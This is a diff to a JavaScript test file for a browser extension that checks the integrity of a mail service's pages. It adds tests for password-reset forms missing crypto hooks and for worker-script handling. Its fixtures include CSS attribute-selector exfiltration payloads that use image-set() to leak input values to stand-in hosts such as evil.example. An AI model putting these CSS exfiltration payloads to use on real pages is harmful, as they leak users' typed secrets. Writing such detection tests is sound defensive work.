@@ -765,7 +765,7 @@ test("code_verify_content.js captures transient self-removing scripts, inline ha
   assert.deepEqual(sentReports[0].inlineHandlers, ["img[onerror]"])
   assert.equal(sentReports[0].unsafeUrls.includes(`blob:${origin}/evil-worker`), true)
   assert.deepEqual(sentReports[0].resources, [
-    { url: `${origin}/wasm/elektrine_wasm_bg.wasm`, hash: expectedSri }
+    { url: `${origin}/wasm/elektrine_wasm_bg.wasm`, hash: expectedSri, initiatorType: "fetch" }
   ])
 
   // Trigger a second report() (e.g. later DOM mutation) and verify previously discovered
@@ -782,7 +782,7 @@ test("code_verify_content.js captures transient self-removing scripts, inline ha
   assert.equal(sentReports.length, 2)
   assert.equal(sentReports[1].inline.includes(expectedTransientHash), true)
   assert.deepEqual(sentReports[1].resources, [
-    { url: `${origin}/wasm/elektrine_wasm_bg.wasm`, hash: expectedSri }
+    { url: `${origin}/wasm/elektrine_wasm_bg.wasm`, hash: expectedSri, initiatorType: "fetch" }
   ])
   assert.deepEqual(sentReports[1].inlineHandlers, ["img[onerror]", "div[onclick]"])
 })
@@ -3244,6 +3244,216 @@ test("code_verify_content.js blocks auth password forms stripped of crypto hooks
   const cssReport = await cssRun.flush()
   assert.ok(cssReport.inlineHandlers?.includes("style[attr-selector-exfil]"))
   assert.ok(cssReport.unsafeUrls?.includes("https://attacker.invalid/leak.png"))
+
+  // 4. Med #13: /password/reset and /password/reset/:token MUST enforce formHasExpectedAuthCryptoHook
+  for (const resetPath of ["/password/reset", "/password/reset/tok-abc123"]) {
+    const resetPw = {
+      nodeName: "INPUT",
+      type: "password",
+      value: "new-secret-pass",
+      disabled: false,
+      readOnly: false,
+      attributes: [{ name: "type", value: "password" }, { name: "name", value: "user[password]" }]
+    }
+    const strippedResetForm = {
+      nodeName: "FORM",
+      attributes: [{ name: "action", value: resetPath }, { name: "method", value: "post" }],
+      getAttribute: (k) => (k === "action" ? resetPath : k === "method" ? "post" : null),
+      hasAttribute: (k) => k === "action" || k === "method",
+      elements: [resetPw]
+    }
+    resetPw.form = strippedResetForm
+
+    const resetRun = setupRoute(resetPath, [strippedResetForm, resetPw])
+    const resetReport = await resetRun.flush()
+    assert.ok(
+      resetReport.inlineHandlers?.includes("form:password[missing-crypto-hook]"),
+      `${resetPath} must flag missing-crypto-hook`
+    )
+
+    const resetCaptureSubmit = resetRun.docListeners.get("submit")?.find((l) => l.capture === true)?.fn
+    let resetBlocked = false
+    resetCaptureSubmit({
+      target: strippedResetForm,
+      preventDefault() {
+        resetBlocked = true
+      },
+      stopImmediatePropagation() {}
+    })
+    assert.equal(resetBlocked, true, `${resetPath} must block native submit when crypto hook is missing`)
+    assert.equal(resetPw.disabled, true)
+    assert.equal(resetPw.value, "")
+  }
+
+  // Legitimate /password/reset form inside <div phx-hook="RecoveryPhraseReset"> passes cleanly
+  const legitResetContainer = {
+    nodeName: "DIV",
+    attributes: [{ name: "phx-hook", value: "RecoveryPhraseReset" }],
+    getAttribute: (k) => (k === "phx-hook" ? "RecoveryPhraseReset" : null),
+    hasAttribute: (k) => k === "phx-hook",
+    parentElement: null
+  }
+  const legitResetPw = {
+    nodeName: "INPUT",
+    type: "password",
+    value: "strong-new-pw",
+    disabled: false,
+    attributes: [{ name: "type", value: "password" }]
+  }
+  const legitResetForm = {
+    nodeName: "FORM",
+    parentElement: legitResetContainer,
+    attributes: [{ name: "data-recovery-phrase-form", value: "true" }],
+    getAttribute: (k) => (k === "data-recovery-phrase-form" ? "true" : null),
+    hasAttribute: (k) => k === "data-recovery-phrase-form",
+    elements: [legitResetPw]
+  }
+  legitResetPw.form = legitResetForm
+  const legitResetRun = setupRoute("/password/reset", [legitResetContainer, legitResetForm, legitResetPw])
+  const legitResetReport = await legitResetRun.flush()
+  assert.equal(legitResetReport.inlineHandlers, undefined)
+
+  // Legitimate /password/reset/:token with data-srp-reset-form="true" passes cleanly
+  const legitTokenPw = {
+    nodeName: "INPUT",
+    type: "password",
+    value: "strong-new-pw",
+    disabled: false,
+    attributes: [{ name: "type", value: "password" }]
+  }
+  const legitTokenForm = {
+    nodeName: "FORM",
+    attributes: [
+      { name: "action", value: "/password/reset/tok-123" },
+      { name: "data-srp-reset-form", value: "true" }
+    ],
+    getAttribute: (k) => (k === "action" ? "/password/reset/tok-123" : k === "data-srp-reset-form" ? "true" : null),
+    hasAttribute: (k) => k === "action" || k === "data-srp-reset-form",
+    elements: [legitTokenPw]
+  }
+  legitTokenPw.form = legitTokenForm
+  const legitTokenRun = setupRoute("/password/reset/tok-123", [legitTokenForm, legitTokenPw])
+  const legitTokenReport = await legitTokenRun.flush()
+  assert.equal(legitTokenReport.inlineHandlers, undefined)
+
+  // 5. Med #15: CSS image-set() and -webkit-image-set() exfiltration + bare string URLs
+  const imageSetExfilStyle = {
+    nodeName: "STYLE",
+    textContent: 'input[value^="s"] { background-image: image-set("https://evil.example/leak-s" 1x, "/api/beacon" 2x type("image/png")); }'
+  }
+  const webkitImageSetStyle = {
+    nodeName: "STYLE",
+    textContent: ".badge { background-image: -webkit-image-set('https://evil.example/wk.png' 1x); }"
+  }
+  const benignImageSetStyle = {
+    nodeName: "STYLE",
+    textContent: '.hero { background-image: image-set("/assets/hero.webp" 1x type("image/webp")); }'
+  }
+  const imgSetRun = setupRoute("/mail", [], [imageSetExfilStyle, webkitImageSetStyle, benignImageSetStyle])
+  const imgSetReport = await imgSetRun.flush()
+  assert.ok(imgSetReport.inlineHandlers?.includes("style[attr-selector-exfil]"))
+  assert.ok(imgSetReport.unsafeUrls?.includes("https://evil.example/leak-s"))
+  assert.ok(imgSetReport.unsafeUrls?.includes("https://mail.elektrine.test/api/beacon"))
+  assert.ok(imgSetReport.unsafeUrls?.includes("https://evil.example/wk.png"))
+  assert.equal(imgSetReport.unsafeUrls?.includes("https://mail.elektrine.test/assets/hero.webp"), false)
+  assert.equal(imgSetReport.unsafeUrls?.some((u) => u.includes("image/webp")), false)
+})
+
+test("code_verify_content.js propagates worker/sharedworker initiatorType even when URL is also preloaded via <link>", async () => {
+  const contentScript = readFileSync(join(here, "code_verify_content.js"), "utf8")
+  const origin = "https://mail.elektrine.test"
+  const workerUrl = `${origin}/assets/worker-chunk.js`
+  const sent = []
+  let enabledCb = null
+  let scheduled = null
+
+  const preloadLink = {
+    nodeName: "LINK",
+    rel: "modulepreload",
+    href: workerUrl,
+    integrity: "sha384-WORKER",
+    attributes: [
+      { name: "rel", value: "modulepreload" },
+      { name: "href", value: workerUrl },
+      { name: "integrity", value: "sha384-WORKER" }
+    ],
+    getAttribute: (k) => (k === "rel" ? "modulepreload" : k === "href" ? workerUrl : k === "integrity" ? "sha384-WORKER" : null),
+    hasAttribute: (k) => k === "rel" || k === "href" || k === "integrity"
+  }
+
+  const sandbox = {
+    URL,
+    TextEncoder,
+    Uint8Array,
+    crypto,
+    btoa,
+    setTimeout(fn) {
+      scheduled = fn
+      return 1
+    },
+    clearTimeout() {
+      scheduled = null
+    },
+    location: { origin, href: `${origin}/mail`, pathname: "/mail", protocol: "https:" },
+    navigator: {
+      serviceWorker: {
+        controller: { scriptURL: `${origin}/sw.js` },
+        getRegistrations: async () => []
+      }
+    },
+    performance: {
+      getEntriesByType(type) {
+        if (type !== "resource") return []
+        return [
+          { name: workerUrl, initiatorType: "fetch" },
+          { name: workerUrl, initiatorType: "worker" }
+        ]
+      }
+    },
+    MutationObserver: class {
+      observe() {}
+      disconnect() {}
+    },
+    document: {
+      readyState: "complete",
+      documentElement: {},
+      body: {},
+      querySelector: () => null,
+      querySelectorAll(sel) {
+        if (sel.includes("link")) return [preloadLink]
+        return []
+      },
+      addEventListener() {}
+    },
+    addEventListener() {},
+    chrome: {
+      runtime: {
+        lastError: null,
+        onMessage: { addListener() {} },
+        sendMessage(msg, cb) {
+          if (msg.type === "code-verify:enabled") {
+            enabledCb = cb
+            return
+          }
+          if (msg.type === "code-verify:report") {
+            sent.push(msg.report)
+            cb?.({ status: "unverifiable_service_worker" })
+          }
+        }
+      }
+    }
+  }
+  sandbox.globalThis = sandbox
+  vm.runInNewContext(contentScript, sandbox)
+  enabledCb({ enabled: true })
+  await Promise.resolve()
+  if (scheduled) await scheduled()
+
+  assert.equal(sent.length, 1)
+  const workerResource = sent[0].resources.find((r) => r.url === workerUrl)
+  assert.ok(workerResource, "worker resource must be retained in report.resources even when preloaded")
+  assert.equal(workerResource.initiatorType, "worker")
+  assert.equal(workerResource.hash, "sha384-SW_CONTROLLED_REJECTED")
 })
 
 test("checkReport defers missing <meta name='elektrine-wasm-integrity'> only while <head> is still parsing without wasm or sensitive inputs", () => {
@@ -3450,4 +3660,38 @@ test("verifyPage closes SW TOCTOU gap via browser-enforced <script type='importm
   )
   assert.equal(tamperedRes.status, "failed")
   assert.ok(tamperedRes.problems.some((p) => p.includes("differs from the signed release")))
+
+  // 5) Med #15: Web Worker / SharedWorker scripts under an allowlisted SW MUST NOT
+  //    be exempted via document importMapIntegrity (browsers ignore document import maps in workers).
+  for (const workerInitiator of ["worker", "sharedworker"]) {
+    const workerRes = await verifyPage(
+      origin,
+      {
+        tags: [{ url: `${origin}/assets/app.js`, integrity: "sha384-APP" }],
+        inline: [],
+        resources: [
+          {
+            url: `${origin}/assets/chunk-lazy.js`,
+            hash: "sha384-SW_CONTROLLED_REJECTED",
+            initiatorType: workerInitiator
+          }
+        ],
+        wasmIntegrityMeta: { "/wasm/elektrine_wasm_bg.wasm": "sha384-WASM" },
+        importMapIntegrity: {
+          "/assets/app.js": "sha384-APP",
+          "/assets/chunk-lazy.js": "sha384-LAZY"
+        },
+        importMapIntegrityEnforced: true,
+        serviceWorkers: [`${origin}/sw.js`],
+        serviceWorkerControlled: true
+      },
+      { fetchImpl, ...server.verifyOpts }
+    )
+    assert.equal(
+      workerRes.status,
+      "unverifiable_service_worker",
+      `${workerInitiator} resource must remain unverifiable_service_worker even when in importMapIntegrity`
+    )
+    assert.deepEqual(workerRes.unverifiableResources, ["/assets/chunk-lazy.js"])
+  }
 })
